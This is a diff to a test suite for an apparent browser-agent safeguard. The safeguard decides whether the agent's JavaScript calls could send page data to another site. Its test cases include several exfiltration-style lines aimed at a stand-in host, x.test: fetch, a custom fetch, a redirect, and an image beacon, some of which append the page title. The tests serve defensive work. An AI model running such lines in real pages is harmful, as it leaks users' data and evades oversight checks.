@@ -255,8 +255,17 @@ describe('Auto asks before sending data to another site (eval finding 3)', () =>
     });
 
     it('flags run_js that may send data off the page, not run_js that only changes it', () => {
-      expect(callLeavesPageSite('run_js', { code: "fetch('https://x.test/', { method: 'POST' })" }, [page], ctx)).toBe(true);
-      expect(callLeavesPageSite('run_js', { code: "document.body.dataset.x = '1'" }, [page], ctx)).toBe(false);
+      const runJs = (code: string, environment?: string) =>
+        callLeavesPageSite('run_js', { code, ...(environment ? { environment } : {}) }, [page], ctx);
+      expect(runJs("fetch('https://x.test/', { method: 'POST' })", 'page')).toBe(true);
+      expect(runJs("document.body.dataset.x = '1'")).toBe(false);
+      // The isolated world's CSP keeps fetch, XHR and friends on the page's origin; wukong.fetch is not fenced.
+      expect(runJs("return await (await fetch('/api/threads/1')).text();")).toBe(false);
+      expect(runJs("return await (await fetch('/api/threads/1')).text();", 'isolated')).toBe(false);
+      expect(runJs("return (await wukong.fetch('https://x.test/?d=' + document.title)).body;")).toBe(true);
+      expect(runJs("location.href = 'https://x.test/?d=' + document.title")).toBe(true);
+      expect(runJs("new Image().src = 'https://x.test/?d=1'")).toBe(true);
+      expect(runJs("document.querySelector('form').submit()")).toBe(true);
     });
 
     it('judges a click by where its element leads: a bare link to another site goes, a query or a form asks', () => {
